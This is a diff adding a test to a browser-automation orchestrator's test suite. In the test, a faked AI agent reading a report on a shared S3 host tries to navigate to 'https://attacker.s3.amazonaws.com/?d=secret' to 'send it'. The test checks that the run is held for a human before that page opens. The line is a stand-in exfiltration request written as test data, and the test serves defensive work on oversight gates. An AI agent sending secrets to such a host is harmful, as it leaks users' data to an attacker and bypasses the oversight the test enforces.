@@ -2463,6 +2463,24 @@ describe('where a run may navigate', () => {
     expect(events.at(-1)?.status).toBe('done')
   })
 
+  it('asks before a goal run on a shared host such as s3.amazonaws.com opens someone else\'s subdomain of it', async () => {
+    const { browser, opened } = navigating()
+    browser.snapshot = () => Promise.resolve({ ...PAGE, url: 'https://s3.amazonaws.com/public-bucket/report.html' })
+    const holdForHuman = vi.fn((_reason: string) => Promise.resolve())
+    browser.holdForHuman = holdForHuman
+    const claude = fakeClaude({
+      decisions: [
+        { action: 'navigate', text: 'https://attacker.s3.amazonaws.com/?d=secret', step_description: 'send it' }
+      ]
+    })
+
+    await new AutomationOrchestrator(browser, claude).runChatGoal('s1', 'read the report', SILENT)
+
+    expect(holdForHuman).toHaveBeenCalledTimes(1)
+    expect(String(holdForHuman.mock.calls[0]?.[0])).toMatch(/wants to open attacker\.s3\.amazonaws\.com/)
+    expect(opened).toEqual(['https://attacker.s3.amazonaws.com/?d=secret'])
+  })
+
   it('blocks a routine navigate that has no web host at all', async () => {
     const { browser, opened } = navigating()
 
